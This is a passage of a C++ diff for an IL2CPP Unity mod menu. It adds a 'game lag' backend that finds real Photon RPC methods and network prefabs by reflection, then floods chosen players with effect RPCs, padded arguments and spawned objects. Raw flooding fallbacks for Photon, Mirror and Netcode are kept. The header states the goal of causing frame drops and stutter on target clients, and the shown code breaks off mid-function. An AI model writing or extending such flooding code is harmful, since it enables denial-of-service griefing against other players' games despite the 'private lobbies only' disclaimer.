@@ -5,22 +5,37 @@
 #include <cmath>
 #include <cstdio>
 #include <cstring>
+#include <cstdint>
 #include <string>
+#include <unordered_map>
+#include <unordered_set>
 #include <vector>
 
 // ===========================================================================
-// Universal network lag backend (v4.3)
+// Universal game-lag + network lag backend (v4.3.0)
 //
-// All traffic here is generated with plain IL2CPP reflection, so the same mods
-// work on every Unity version:
-//   - Photon PUN / Realtime: targeted RaiseEvent floods + PhotonView RPC floods
+// "Game lag" makes the TARGET's own game do real work instead of sending
+// dummy network traffic that the game throws away:
+//   - Game RPC Storm: discovers real [PunRPC] methods on observed/attached
+//     components of every PhotonView, then calls PhotonView.RPC targeting the
+//     chosen player(s). The target's client runs its own effect/sound/gameplay
+//     methods thousands of times -> FPS drops, GC churn and stutter.
+//   - Game Effect Spam: same discovery, filtered to effect/sound/particle/anim
+//     RPCs and padded string arguments to maximize per-call client load.
+//   - Game Prefab Storm: spawns real auto-detected PhotonNetwork prefabs at the
+//     target's position and recycles/destroys them, forcing the target's game
+//     to instantiate/deserialize/render/physics-simulate objects non-stop.
+// Network-only fallbacks remain available:
+//   - Photon PUN / Realtime: RaiseEvent floods + raw PhotonView.RPC floods
 //   - Mirror: NetworkClient/NetworkConnection message floods
-//   - Unity Netcode for GameObjects: repeated RPC-like NetworkBehaviour calls
+//   - Unity Netcode for GameObjects: ServerRpc/NetworkBehaviour calls
 //   - anything else: best-effort generic flood using whichever transport exists
 //
-// The mods never patch game code and never call Purchase/Kick/Disconnect style
-// methods. Target selection resolves Photon actors from PlayerListOthers and
-// falls back to a lobby-wide broadcast when a target cannot be resolved.
+// All traffic is generated with plain IL2CPP reflection, so the same mods work
+// on every Unity version. The mods never patch game code and never call
+// Purchase/Kick/Disconnect style methods. Prefab Storm is lobby-wide because
+// PhotonNetwork.Instantiate broadcasts to the room; targeted methods only send
+// to the resolved actor(s). Private/offline lobbies only.
 // ===========================================================================
 
 namespace UM {
@@ -31,7 +46,7 @@ namespace {
 // ---------------------------------------------------------------------------
 void* LClassOf(void* obj) { return obj ? *reinterpret_cast<void**>(obj) : nullptr; }
 
-const char* LClsName(void* cls) {
+const char* LClsName(const void* cls) {
     return (cls && api.class_get_name) ? api.class_get_name(cls) : nullptr;
 }
 
@@ -119,7 +134,15 @@ struct LPins {
 enum LagBackend { LB_NONE = 0, LB_PHOTON, LB_MIRROR, LB_NETCODE, LB_GENERIC };
 enum LagTargetMode { LT_ALL = 0, LT_NEAREST, LT_AIMED, LT_SELECTED };
 enum LagMethod {
-    LM_AUTO = 0, LM_PHOTON_EVENTS, LM_PHOTON_RPC, LM_MIRROR, LM_NGO, LM_GENERIC
+    LM_AUTO = 0,
+    LM_GAME_RPC,
+    LM_GAME_EFFECT,
+    LM_GAME_PREFAB,
+    LM_PHOTON_EVENTS,
+    LM_PHOTON_RPC,
+    LM_MIRROR,
+    LM_NGO,
+    LM_GENERIC
 };
 
 struct LagTargetInfo {
@@ -155,14 +178,28 @@ struct LagState {
     float nextErrorLog = 0.f;
     std::string lastError;
     int seq = 0;
+
+    int rpcCount = 0;
+    int rpcConfirmed = 0;
+    int rpcEffect = 0;
+    int prefabCount = -1;
+    bool prefabStormUsed = false;
 };
 
 LagState g_lag;
 
 const char* kMethodNames[] = {
-        "Auto", "Photon Targeted Events", "Photon RPC Storm",
-        "Mirror Message Flood", "Netcode RPC Flood", "Generic Sync Storm"
+        "Auto (game load first)",
+        "Game RPC Storm (targeted)",
+        "Game Effect Spam (targeted)",
+        "Game Prefab Storm (lobby)",
+        "Photon Targeted Events",
+        "Photon Raw RPC Flood",
+        "Mirror Message Flood",
+        "Netcode RPC Flood",
+        "Generic Sync Storm"
 };
+const int kMethodCount = (int) (sizeof(kMethodNames) / sizeof(kMethodNames[0]));
 
 int PayloadBytes() {
     static const int k[] = {96, 192, 320, 480, 768};
@@ -736,6 +773,781 @@ void* LFindClassByNameInMethod(void* cls, const char* methodName, const char* cl
     return nullptr;
 }
 
+// ---------------------------------------------------------------------------
+// v4.3 real in-game RPC discovery + game-load batches
+// ---------------------------------------------------------------------------
+std::string LLower(const char* s) {
+    std::string out;
+    if (!s) return out;
+    out.reserve(strlen(s));
+    for (const char* c = s; *c; c++) out.push_back((char) std::tolower((unsigned char) *c));
+    return out;
+}
+
+bool LStarts(const std::string& s, const char* p) {
+    if (!p) return false;
+    size_t n = strlen(p);
+    return s.size() >= n && s.compare(0, n, p) == 0;
+}
+
+bool LContainsAny(const std::string& lower, std::initializer_list<const char*> keys) {
+    for (const char* k : keys) {
+        if (k && *k && lower.find(k) != std::string::npos) return true;
+    }
+    return false;
+}
+
+bool LIsEffectName(const std::string& lower) {
+    return LContainsAny(lower, {
+            "play", "sound", "sfx", "audio", "effect", "particle", "vfx", "fx",
+            "emote", "anim", "dance", "gesture", "hit", "tap", "drum", "impact",
+            "explode", "explosion", "fire", "shoot", "shot", "laser", "beam",
+            "flash", "shake", "trail", "spark", "smoke", "burst", "splash",
+            "confetti", "pulse", "shock", "ripple", "glow", "visual", "spawn",
+            "create", "show", "ring", "wave", "charge", "tween", "motion", "swing"
+    });
+}
+
+bool LMethodNameBlocked(const std::string& lower, bool confirmed) {
+    if (lower.size() < 2) return false;
+    if (LStarts(lower, "get_") || LStarts(lower, "set_") || LStarts(lower, "add_") ||
+        LStarts(lower, "remove_") || LStarts(lower, "op_") || LStarts(lower, ".c") ||
+        LStarts(lower, "<") || LStarts(lower, "delegate") || LStarts(lower, "invoke"))
+        return true;
+    if (LContainsAny(lower, {"equals", "gethashcode", "gettype", "tostring", "finalize",
+                             "memberwiseclone", "compareto"}))
+        return true;
+    // Unity / Photon engine callbacks are never game RPCs we want to spam.
+    static const char* kCallbacks[] = {
+            "awake", "start", "update", "fixedupdate", "lateupdate", "onenable",
+            "ondisable", "ondestroy", "onvalidate", "onreset", "ongui",
+            "oncollisionenter", "oncollisionstay", "oncollisionexit",
+            "oncollisionenter2d", "oncollisionstay2d", "oncollisionexit2d",
+            "ontriggerenter", "ontriggerstay", "ontriggerexit",
+            "ontriggerenter2d", "ontriggerstay2d", "ontriggerexit2d",
+            "onapplicationquit", "onapplicationpause", "onapplicationfocus",
+            "onbecamevisible", "onbecameinvisible", "onwillrenderobject",
+            "onprerender", "onpostrender", "onrenderobject", "ondrawgizmos",
+            "onmouseenter", "onmouseover", "onmouseexit", "onmousedown",
+            "onmouseup", "onmousedrag", "onparticlecollision", "onjointbreak",
+            "onphotoninstantiate", "onphotonserializeview", "onjoinedroom",
+            "onleftroom", "onplayerenteredroom", "onplayerleftroom",
+            "onmasterclientswitched", "onphotonplayerconnected",
+            "onphotonplayerdisconnected", "onprenetdelete", "onpostnetserialize",
+            "onprenetserialize", "onphotonviewownerchange", "onownershiptrasfered",
+            "onownershiptrastransfered", "onownershiptransfered", "onroompropertiesupdate",
+            "onplayerpropertiesupdate", "onownedpropertiesupdate", "onevent",
+            "onconnectedtomaster", "ondisconnected", "onconnected", "onjoinedlobby",
+            "onleftlobby", "oncreatedroom", "oncreateroomfailed", "onjoinroomfailed",
+            "onjoinrandomfailed", "onoperationresponse", "onstatuschanged", nullptr
+    };
+    for (int i = 0; kCallbacks[i]; i++)
+        if (lower == kCallbacks[i]) return true;
+    // Unconfirmed heuristic candidates starting with "On" are almost always
+    // engine callbacks (OnCollision..., OnTrigger..., OnPhoton...).
+    if (!confirmed && LStarts(lower, "on")) return true;
+    return false;
+}
+
+bool LMethodDangerous(const std::string& lower) {
+    return LContainsAny(lower, {
+            "kick", "ban", "disconnect", "leave", "quit", "shutdown", "purchase",
+            "buy", "destroy", "despawn", "delete", "remove", "reset", "close",
+            "connect", "join", "master", "owner", "auth", "login", "token",
+            "money", "currency", "wallet", "save", "load", "report", "block",
+            "mute", "vote", "teleport", "damage", "kill", "die", "respawn",
+            "unlock", "grant", "give", "take", "drop", "equip", "purchase",
+            "possession", "setadmin", "admin"
+    });
+}
+
+bool LRefKindAllowed(int k) {
+    return k == 0x0e || k == 0x12 || k == 0x14 || k == 0x15 || k == 0x1c || k == 0x1d;
+}
+
+bool LReadRefField(void* obj, const void* field, void*& out) {
+    out = nullptr;
+    if (!obj || !field) return false;
+    if (api.field_get_type) {
+        TypeInfo ti = ParseType(api.field_get_type(field));
+        if (ti.kind != 0 && !LRefKindAllowed(ti.kind)) return false;
+        if (ti.byref) return false;
+    }
+    void* v = nullptr;
+    if (!GetInstanceFieldRaw(obj, field, &v, sizeof(v)) || !v) return false;
+    out = v;
+    return true;
+}
+
+void LCollectObjects(void* coll, std::vector<void*>& out, size_t cap) {
+    if (!coll || !IsPlausibleObject(coll) || cap == 0) return;
+    void* cls = LClassOf(coll);
+    if (!cls) return;
+    const char* cn = LClsName(cls);
+    if (cn && strstr(cn, "[]")) {
+        uint32_t n = ArrayLength(coll);
+        if (n > cap) n = (uint32_t) cap;
+        for (uint32_t i = 0; i < n; i++) {
+            void* e = ArrayGet<void*>(coll, i);
+            if (e && IsPlausibleObject(e)) out.push_back(e);
+        }
+        return;
+    }
+    MethodRef getCount = FindMethod(cls, "get_Count", {}, false);
+    MethodRef getItem = FindMethod(cls, "get_Item", {TS::Int()}, false);
+    if (getCount.valid() && getItem.valid() && api.runtime_invoke) {
+        bool cok = false;
+        void* cr = LInvokeGet(getCount, coll, nullptr, &cok);
+        int n = cok ? LUnboxInt(cr, 0) : 0;
+        if (n < 0) n = 0;
+        if (n > (int) cap) n = (int) cap;
+        for (int i = 0; i < n; i++) {
+            void* p[1] = {&i};
+            bool iok = false;
+            void* e = LInvokeGet(getItem, coll, p, &iok);
+            if (iok && e && IsPlausibleObject(e)) out.push_back(e);
+        }
+        return;
+    }
+    MethodRef getEnum = FindMethod(cls, "GetEnumerator", {}, false);
+    if (!getEnum.valid() || !api.runtime_invoke) return;
+    bool eok = false;
+    void* en = LInvokeGet(getEnum, coll, nullptr, &eok);
+    if (!eok || !en || !IsPlausibleObject(en)) return;
+    LPins pins;
+    pins.add(en);
+    void* ecls = LClassOf(en);
+    if (!ecls) return;
+    MethodRef move = FindMethod(ecls, "MoveNext", {}, false);
+    MethodRef cur = FindMethod(ecls, "get_Current", {}, false);
+    if (!move.valid() || !cur.valid()) return;
+    for (size_t i = 0; i < cap; i++) {
+        bool mok = false;
+        void* mr = LInvokeGet(move, en, nullptr, &mok);
+        if (!mok || !LUnboxBool(mr, false)) break;
+        bool cok = false;
+        void* e = LInvokeGet(cur, en, nullptr, &cok);
+        if (cok && e && IsPlausibleObject(e)) out.push_back(e);
+    }
+}
+
+void* LPunRpcAttr() {
+    static void* cls = nullptr;
+    static bool tried = false;
+    if (!tried) {
+        tried = true;
+        cls = FindClass("Photon.Pun", "PunRPC");
+        if (!cls) cls = FindClass("", "PunRPC");
+        if (!cls) cls = FindClass("Photon.Pun", "PunRPCAttribute");
+        if (!cls) cls = FindClass("", "PunRPCAttribute");
+        if (!cls) cls = FindClass("Photon", "RPC");
+        if (!cls) cls = FindClassAnywhere("PunRPC");
+        if (!cls) cls = FindClassAnywhere("PunRPCAttribute");
+    }
+    return cls;
+}
+
+bool LCanCheckAttrs() {
+    return api.custom_attrs_from_method && api.custom_attrs_has_attr && LPunRpcAttr();
+}
+
+bool LIsEngineClass(const char* ns, const char* cn) {
+    const char* n = ns ? ns : "";
+    if (strncmp(n, "UnityEngine", 11) == 0 || strncmp(n, "Unity.", 6) == 0 ||
+        strncmp(n, "Unity.Netcode", 13) == 0 || strncmp(n, "Photon", 6) == 0 ||
+        strncmp(n, "ExitGames", 9) == 0 || strncmp(n, "System", 6) == 0 ||
+        strncmp(n, "Mirror", 6) == 0 || strncmp(n, "TMPro", 5) == 0 ||
+        strncmp(n, "Oculus", 6) == 0 || strncmp(n, "Meta", 4) == 0)
+        return true;
+    if (!cn) return true;
+    return strcmp(cn, "MonoBehaviour") == 0 || strcmp(cn, "Behaviour") == 0 ||
+           strcmp(cn, "Component") == 0 || strcmp(cn, "Object") == 0 ||
+           strcmp(cn, "PhotonView") == 0 || strcmp(cn, "NetworkBehaviour") == 0;
+}
+
+enum LRpcParamKind : uint8_t {
+    LP_NONE = 0,
+    LP_BOOL, LP_I1, LP_U1, LP_I2, LP_U2, LP_I4, LP_U4, LP_I8, LP_U8,
+    LP_R4, LP_R8, LP_CHAR, LP_STRING,
+    LP_VEC2, LP_VEC3, LP_VEC4, LP_QUAT, LP_COLOR,
+    LP_UNSUPPORTED
+};
+
+struct LRpcParam {
+    uint8_t kind = LP_UNSUPPORTED;
+    const void* cls = nullptr;
+};
+
+struct LRpcEntry {
+    void* view = nullptr;
+    int ownerActor = 0;
+    const void* compCls = nullptr;
+    const void* method = nullptr;
+    std::string name;
+    std::string clsName;
+    uint8_t pc = 0;
+    LRpcParam params[4];
+    bool confirmed = false;
+    bool effect = false;
+    int weight = 1;
+};
+
+uint8_t LKindFromPrimitive(int k) {
+    switch (k) {
+        case 0x02: return LP_BOOL;
+        case 0x03: return LP_CHAR;
+        case 0x04: return LP_I1;
+        case 0x05: return LP_U1;
+        case 0x06: return LP_I2;
+        case 0x07: return LP_U2;
+        case 0x08: return LP_I4;
+        case 0x09: return LP_U4;
+        case 0x0a: return LP_I8;
+        case 0x0b: return LP_U8;
+        case 0x0c: return LP_R4;
+        case 0x0d: return LP_R8;
+        case 0x0e: return LP_STRING;
+        default: return LP_UNSUPPORTED;
+    }
+}
+
+LRpcParam LClassifyParam(const void* type) {
+    LRpcParam out;
+    TypeInfo ti = ParseType(type);
+    if (ti.byref) return out;
+    int k = ti.kind;
+    if (k == 0x11 && ti.klass) {
+        // Enum: use the underlying value__ field type. Other value types are
+        // only accepted for known Unity math structs with exact layouts.
+        void* vf = FindField(ti.klass, "value__");
+        if (vf && api.field_get_type) {
+            TypeInfo vt = ParseType(api.field_get_type(vf));
+            if (vt.byref) return out;
+            uint8_t pk = LKindFromPrimitive(vt.kind);
+            if (pk != LP_UNSUPPORTED) out.kind = pk;
+            return out;
+        }
+        const char* cn = LClsName(ti.klass);
+        if (!cn) return out;
+        if (strcmp(cn, "Vector2") == 0) { out.kind = LP_VEC2; out.cls = ti.klass; }
+        else if (strcmp(cn, "Vector3") == 0) { out.kind = LP_VEC3; out.cls = ti.klass; }
+        else if (strcmp(cn, "Vector4") == 0) { out.kind = LP_VEC4; out.cls = ti.klass; }
+        else if (strcmp(cn, "Quaternion") == 0) { out.kind = LP_QUAT; out.cls = ti.klass; }
+        else if (strcmp(cn, "Color") == 0) { out.kind = LP_COLOR; out.cls = ti.klass; }
+        return out;
+    }
+    out.kind = LKindFromPrimitive(k);
+    return out;
+}
+
+void* LBoxSystem(const char* name, const void* data) {
+    if (!api.value_box || !name || !data) return nullptr;
+    void* cls = FindClass("System", name);
+    if (!cls) return nullptr;
+    return api.value_box(cls, const_cast<void*>(data));
+}
+
+void* LBoxRpcPrimitive(uint8_t kind) {
+    switch (kind) {
+        case LP_BOOL: { uint8_t v = 1; return LBoxSystem("Boolean", &v); }
+        case LP_I1: { int8_t v = 1; return LBoxSystem("SByte", &v); }
+        case LP_U1: { uint8_t v = 1; return LBoxSystem("Byte", &v); }
+        case LP_I2: { int16_t v = 1; return LBoxSystem("Int16", &v); }
+        case LP_U2: { uint16_t v = 1; return LBoxSystem("UInt16", &v); }
+        case LP_I4: { int32_t v = 0; return LBoxSystem("Int32", &v); }
+        case LP_U4: { uint32_t v = 0; return LBoxSystem("UInt32", &v); }
+        case LP_I8: { int64_t v = 0; return LBoxSystem("Int64", &v); }
+        case LP_U8: { uint64_t v = 0; return LBoxSystem("UInt64", &v); }
+        case LP_R4: { float v = 0.5f; return LBoxSystem("Single", &v); }
+        case LP_R8: { double v = 0.5; return LBoxSystem("Double", &v); }
+        case LP_CHAR: { uint16_t v = 65; return LBoxSystem("Char", &v); }
+        default: return nullptr;
+    }
+}
+
+bool LViewObserved(void* view, void* pvCls, std::vector<void*>& out) {
+    if (!view || !pvCls) return false;
+    void* coll = nullptr;
+    static const char* kFields[] = {
+            "observed", "ObservedComponents", "observedComponents", nullptr
+    };
+    for (int i = 0; kFields[i] && !coll; i++) {
+        void* f = FindField(pvCls, kFields[i]);
+        if (f) LReadRefField(view, f, coll);
+    }
+    if (!coll) {
+        MethodRef g = FindMethod(pvCls, "get_ObservedComponents", {}, false);
+        if (g.valid()) {
+            bool ok = false;
+            void* r = LInvokeGet(g, view, nullptr, &ok);
+            if (ok) coll = r;
+        }
+    }
+    if (!coll) return false;
+    LPins pins;
+    pins.add(coll);
+    LCollectObjects(coll, out, 32);
+    return !out.empty();
+}
+
+void LScanComponentRpcs(const void* view, int ownerActor, void* comp,
+                        std::vector<LRpcEntry>& out, std::unordered_set<std::string>& seen,
+                        int& confirmedCount, int& effectCount) {
+    if (!comp || !IsPlausibleObject(comp) || out.size() >= 256) return;
+    void* cls0 = LClassOf(comp);
+    if (!cls0) return;
+    const void* cur = cls0;
+    for (int depth = 0; cur && depth < 5; depth++) {
+        const char* ns = api.class_get_namespace ? api.class_get_namespace(cur) : "";
+        const char* cn = LClsName(cur);
+        if (!cn || LIsEngineClass(ns, cn)) break;
+        std::string lcls = LLower(cn);
+        if (LStarts(lcls, "<") || LContainsAny(lcls, {"serialization", "serialize", "photon"})) {
+            cur = api.class_get_parent(cur);
+            continue;
+        }
+        void* iter = nullptr;
+        const void* m = nullptr;
+        while ((m = api.class_get_methods(cur, &iter))) {
+            if (out.size() >= 256) break;
+            const char* mn = api.method_get_name ? api.method_get_name(m) : nullptr;
+            if (!mn || !*mn) continue;
+            std::string lower = LLower(mn);
+            if (LMethodNameBlocked(lower, true)) continue;
+            if (LMethodDangerous(lower)) continue;
+            bool confirmed = LCanCheckAttrs() && MethodHasAttribute(m, LPunRpcAttr());
+            if (!confirmed) {
+                if (LMethodNameBlocked(lower, false)) continue;
+                bool heuristic = lower.find("rpc") != std::string::npos || LIsEffectName(lower);
+                if (!heuristic) continue;
+            }
+            if (api.method_get_flags) {
+                uint32_t iflags = 0;
+                uint32_t flags = api.method_get_flags(m, &iflags);
+                if (flags & 0x0010u) continue; // static
+                if (flags & 0x0400u) continue; // abstract
+            }
+            uint32_t pc = api.method_get_param_count ? api.method_get_param_count(m) : 0;
+            if (pc > 4) continue;
+            LRpcEntry e;
+            e.view = const_cast<void*>(view);
+            e.ownerActor = ownerActor;
+            e.compCls = cls0;
+            e.method = m;
+            e.name = mn;
+            e.clsName = cn;
+            e.pc = (uint8_t) pc;
+            e.confirmed = confirmed;
+            bool paramsOk = true;
+            for (uint32_t i = 0; i < pc; i++) {
+                const void* pt = api.method_get_param ? api.method_get_param(m, i) : nullptr;
+                e.params[i] = LClassifyParam(pt);
+                if (e.params[i].kind == LP_UNSUPPORTED) { paramsOk = false; break; }
+            }
+            if (!paramsOk) continue;
+            e.effect = LIsEffectName(lower);
+            int w = 1 + (confirmed ? 4 : 0) + (e.effect ? 3 : 0) +
+                    (lower.find("rpc") != std::string::npos ? 1 : 0) + (pc > 0 ? 1 : 0);
+            if (LContainsAny(lcls, {"rig", "avatar", "player", "cosmetic", "visual",
+                                    "effect", "sound", "audio", "emote"}))
+                w += 2;
+            if (e.effect) w += 2;
+            e.weight = w;
+            std::string key = std::to_string((uintptr_t) view) + ":" +
+                              std::to_string((uintptr_t) m);
+            if (!seen.insert(key).second) continue;
+            if (confirmed) confirmedCount++;
+            if (e.effect) effectCount++;
+            out.push_back(std::move(e));
+        }
+        cur = api.class_get_parent(cur);
+    }
+}
+
+std::vector<LRpcEntry> g_rpcEntries;
+bool g_rpcScanned = false;
+float g_rpcNextScan = 0.f;
+float g_rpcHeavyNext = 0.f;
+int g_rpcLastLogged = -1;
+
+void LRefreshRpcEntries(bool force) {
+    float now = g_menu ? g_menu->realNow : 0.f;
+    if (!force && g_rpcScanned && now < g_rpcNextScan) return;
+    g_rpcScanned = true;
+    g_rpcNextScan = now + (g_rpcEntries.empty() ? 10.f : 20.f);
+    g_rpcEntries.clear();
+    LDetectBackend();
+    if (g_lag.backend != LB_PHOTON) {
+        g_lag.rpcCount = 0;
+        g_lag.rpcConfirmed = 0;
+        g_lag.rpcEffect = 0;
+        return;
+    }
+    void* pvCls = LPhotonViewClass();
+    if (!pvCls) {
+        g_lag.rpcCount = 0;
+        g_lag.rpcConfirmed = 0;
+        g_lag.rpcEffect = 0;
+        return;
+    }
+    struct LViewRec {
+        void* view = nullptr;
+        int owner = 0;
+        std::vector<void*> comps;
+    };
+    std::vector<LViewRec> vrecs;
+    std::unordered_set<void*> seenViews;
+    auto views = FindObjectsOfType(pvCls);
+    for (void* v : views) {
+        if (vrecs.size() >= 120) break;
+        if (!v || !IsPlausibleObject(v) || !seenViews.insert(v).second) continue;
+        LViewRec r;
+        r.view = v;
+        r.owner = LOwnerActorOfView(v, pvCls);
+        LViewObserved(v, pvCls, r.comps);
+        vrecs.push_back(std::move(r));
+    }
+    if (vrecs.empty()) {
+        g_lag.rpcCount = 0;
+        g_lag.rpcConfirmed = 0;
+        g_lag.rpcEffect = 0;
+        return;
+    }
+    std::vector<LRpcEntry> all;
+    std::unordered_set<std::string> seen;
+    int confirmedCount = 0, effectCount = 0;
+    for (auto& vr : vrecs) {
+        for (void* comp : vr.comps)
+            LScanComponentRpcs(vr.view, vr.owner, comp, all, seen, confirmedCount, effectCount);
+    }
+    // If observed components yielded few candidates, scan every MonoBehaviour
+    // attached to the PhotonView GameObjects (PUN RPC lookup also finds methods
+    // on non-observed components of the same GameObject). Throttled separately
+    // so this full-scene walk does not itself cause local hitches.
+    if (all.size() < 12 && cBehaviour && (force || now >= g_rpcHeavyNext)) {
+        g_rpcHeavyNext = now + 60.f;
+        std::unordered_map<void*, std::vector<void*>> byGo;
+        auto behaviours = FindObjectsOfType(cBehaviour);
+        int lim = (int) behaviours.size();
+        if (lim > 6000) lim = 6000;
+        for (int i = 0; i < lim; i++) {
+            void* b = behaviours[i];
+            if (!b || !IsPlausibleObject(b) || !IsAlive(b)) continue;
+            void* go = CompGameObject(b);
+            if (!go || !IsPlausibleObject(go)) continue;
+            auto& vec = byGo[go];
+            if (vec.size() < 28) vec.push_back(b);
+        }
+        for (auto& vr : vrecs) {
+            void* go = CompGameObject(vr.view);
+            if (!go) continue;
+            auto it = byGo.find(go);
+            if (it == byGo.end()) continue;
+            for (void* comp : it->second) {
+                if (vr.comps.size() >= 32) break;
+                if (std::find(vr.comps.begin(), vr.comps.end(), comp) != vr.comps.end()) continue;
+                vr.comps.push_back(comp);
+                LScanComponentRpcs(vr.view, vr.owner, comp, all, seen, confirmedCount, effectCount);
+            }
+        }
+    }
+    if (confirmedCount > 0) {
+        all.erase(std::remove_if(all.begin(), all.end(),
+                                 [](const LRpcEntry& e) { return !e.confirmed; }),
+                  all.end());
+    }
+    std::stable_sort(all.begin(), all.end(), [](const LRpcEntry& a, const LRpcEntry& b) {
+        return a.weight > b.weight;
+    });
+    if (all.size() > 192) all.resize(192);
+    int eff = 0, conf = 0;
+    for (auto& e : all) {
+        if (e.confirmed) conf++;
+        if (e.effect) eff++;
+    }
+    g_rpcEntries = std::move(all);
+    g_lag.rpcCount = (int) g_rpcEntries.size();
+    g_lag.rpcConfirmed = conf;
+    g_lag.rpcEffect = eff;
+    if (force || g_rpcLastLogged != g_lag.rpcCount) {
+        g_rpcLastLogged = g_lag.rpcCount;
+        std::string sample;
+        for (size_t i = 0; i < g_rpcEntries.size() && i < 6; i++) {
+            if (i) sample += ",";
+            sample += g_rpcEntries[i].name;
+        }
+        Log("lag game rpc scan: views=%zu entries=%d confirmed=%d effect=%d samples=%s "
+            "attrApi=%d punAttr=%d",
+            vrecs.size(), g_lag.rpcCount, conf, eff,
+            sample.empty() ? "-" : sample.c_str(),
+            (api.custom_attrs_from_method && api.custom_attrs_has_attr) ? 1 : 0,
+            LPunRpcAttr() ? 1 : 0);
+    }
+}
+
+bool LTargetPosForActors(const std::vector<int>& actors, Vector3& out) {
+    out = Vector3(0, 0, 0);
+    std::vector<LagPos> pos;
+    LCollectPositions(pos);
+    for (auto& p : pos) {
+        for (int a : actors) {
+            if (a > 0 && p.actor == a) {
+                out = p.pos;
+                return true;
+            }
+        }
+    }
+    if (!g_menu) return false;
+    Vector3 origin = g_menu->PlayerPos();
+    Vector3 fwd = (g_menu->camT && IsAlive(g_menu->camT))
+                          ? GetForward(g_menu->camT)
+                          : Vector3(0, 0, 1);
+    out = origin + fwd * 2.5f;
+    return false;
+}
+
+bool LGameRpcBatch(const std::vector<int>& actors, const std::vector<void*>& players,
+                   int count, bool heavy, int& sent) {
+    sent = 0;
+    LDetectBackend();
+    if (g_lag.backend != LB_PHOTON) {
+        g_lag.lastError = "game RPC storm needs Photon";
+        return false;
+    }
+    LRefreshRpcEntries(false);
+    if (g_rpcEntries.empty()) {
+        g_lag.lastError = "no game RPCs found (use Scan Game RPCs)";
+        return false;
+    }
+    void* pvCls = LPhotonViewClass();
+    void* playerCls = LPhotonPlayerClass();
+    if (!pvCls) {
+        g_lag.lastError = "PhotonView missing";
+        return false;
+    }
+    MethodRef mPlayer;
+    if (playerCls) mPlayer = LFindRpcOverload(pvCls, playerCls);
+    void* rpcTargetCls = LFindClassByNameInMethod(pvCls, "RPC", "RpcTarget");
+    MethodRef mOthers = rpcTargetCls ? LFindRpcOverload(pvCls, rpcTargetCls) : MethodRef{};
+    if (!mPlayer.valid() && !mOthers.valid()) {
+        g_lag.lastError = "PhotonView.RPC overload missing";
+        return false;
+    }
+    void* cObject = FindClass("System", "Object");
+    if (!cObject || !api.array_new) {
+        g_lag.lastError = "object[] unavailable";
+        return false;
+    }
+    int targetActor = actors.size() == 1 ? actors[0] : 0;
+    bool targeted = g_lag.targetMode != LT_ALL && !players.empty() && mPlayer.valid();
+    std::vector<const LRpcEntry*> pool;
+    if (heavy) {
+        for (auto& e : g_rpcEntries) if (e.effect) pool.push_back(&e);
+    }
+    if (pool.empty()) {
+        for (auto& e : g_rpcEntries) pool.push_back(&e);
+    }
+    std::vector<const LRpcEntry*> cands;
+    if (targetActor > 0) {
+        for (auto* e : pool) if (e->ownerActor == targetActor) cands.push_back(e);
+        for (auto* e : pool) if (e->ownerActor != targetActor) cands.push_back(e);
+    } else {
+        cands = pool;
+    }
+    if (cands.empty()) {
+        g_lag.lastError = "no usable game RPCs";
+        return false;
+    }
+    bool haveLivePlayer = false;
+    for (void* pl : players) if (pl && IsPlausibleObject(pl)) { haveLivePlayer = true; break; }
+    if (targeted && !haveLivePlayer) targeted = false;
+
+    Vector3 tpos{};
+    bool hasTpos = targetActor > 0 && LTargetPosForActors(actors, tpos);
+    std::string pad((size_t) PayloadBytes(), 'x');
+    std::string shortStr = "1";
+    LPins pins;
+    std::unordered_map<const LRpcEntry*, void*> argsCache;
+    std::unordered_map<const LRpcEntry*, void*> nameCache;
+    std::unordered_map<const LRpcEntry*, int> failCount;
+
+    auto buildArgs = [&](const LRpcEntry& e) -> void* {
+        void* arr = api.array_new(cObject, e.pc);
+        if (!arr) return nullptr;
+        pins.add(arr);
+        for (uint8_t i = 0; i < e.pc; i++) {
+            const LRpcParam& p = e.params[i];
+            void* val = nullptr;
+            switch (p.kind) {
+                case LP_STRING: {
+                    const std::string& s = heavy ? pad : shortStr;
+                    val = NewStringRaw(s.c_str());
+                    break;
+                }
+                case LP_VEC2: {
+                    struct LVec2 { float x = 0.f, y = 0.f; };
+                    LVec2 v;
+                    if (api.value_box && p.cls) val = api.value_box(const_cast<void*>(p.cls), &v);
+                    break;
+                }
+                case LP_VEC3: {
+                    Vector3 v = hasTpos ? tpos : Vector3(0, 0, 0);
+                    if (api.value_box && p.cls) val = api.value_box(const_cast<void*>(p.cls), &v);
+                    break;
+                }
+                case LP_VEC4: {
+                    struct LVec4 { float x = 0.f, y = 0.f, z = 0.f, w = 0.f; };
+                    LVec4 v;
+                    if (api.value_box && p.cls) val = api.value_box(const_cast<void*>(p.cls), &v);
+                    break;
+                }
+                case LP_QUAT: {
+                    Quaternion q = Identity();
+                    if (api.value_box && p.cls) val = api.value_box(const_cast<void*>(p.cls), &q);
+                    break;
+                }
+                case LP_COLOR: {
+                    Color c(1.f, 1.f, 1.f, 1.f);
+                    if (api.value_box && p.cls) val = api.value_box(const_cast<void*>(p.cls), &c);
+                    break;
+                }
+                default:
+                    val = LBoxRpcPrimitive(p.kind);
+                    break;
+            }
+            if (!val) return nullptr;
+            ArrayData(arr)[i] = val;
+        }
+        return arr;
+    };
+
+    int iterations = count;
+    if (iterations < 1) iterations = 1;
+    if (iterations > 300) iterations = 300;
+    int failures = 0;
+    size_t idx = 0;
+    size_t skippedEntries = 0;
+    for (int it = 0; it < iterations && sent < 600; it++) {
+        if (cands.empty()) break;
+        const LRpcEntry* e = cands[idx % cands.size()];
+        idx++;
+        int fc = failCount[e];
+        if (fc >= 3) {
+            if (++skippedEntries > cands.size() * 4) break;
+            // advance until a non-failing entry is found
+            bool found = false;
+            for (size_t k = 0; k < cands.size(); k++) {
+                const LRpcEntry* c = cands[(idx + k) % cands.size()];
+                if (failCount[c] < 3) {
+                    e = c;
+                    idx += k + 1;
+                    found = true;
+                    break;
+                }
+            }
+            if (!found) break;
+            fc = failCount[e];
+        }
+        void* view = e->view;
+        if (!view || !IsPlausibleObject(view) || !IsAlive(view)) continue;
+        void* args = nullptr;
+        auto ait = argsCache.find(e);
+        if (ait != argsCache.end()) args = ait->second;
+        else {
+            args = buildArgs(*e);
+            argsCache[e] = args;
+        }
+        if (!args) { failCount[e]++; continue; }
+        void* nameStr = nullptr;
+        auto nit = nameCache.find(e);
+        if (nit != nameCache.end()) nameStr = nit->second;
+        else {
+            nameStr = pins.add(NewStringRaw(e->name.c_str()));
+            nameCache[e] = nameStr;
+        }
+        if (!nameStr) { failCount[e]++; continue; }
+        bool anyOk = false, anyExc = false;
+        if (targeted) {
